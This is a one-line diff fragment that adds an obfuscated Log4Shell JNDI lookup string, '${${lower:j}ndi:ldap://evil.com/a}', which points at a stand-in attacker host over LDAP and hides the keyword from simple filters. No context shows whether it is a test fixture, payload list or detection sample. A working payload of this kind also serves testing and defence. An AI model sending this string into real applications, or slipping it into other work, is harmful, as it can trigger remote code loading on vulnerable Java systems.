@@ -1,0 +1,1 @@
+${${lower:j}ndi:ldap://evil.com/a}
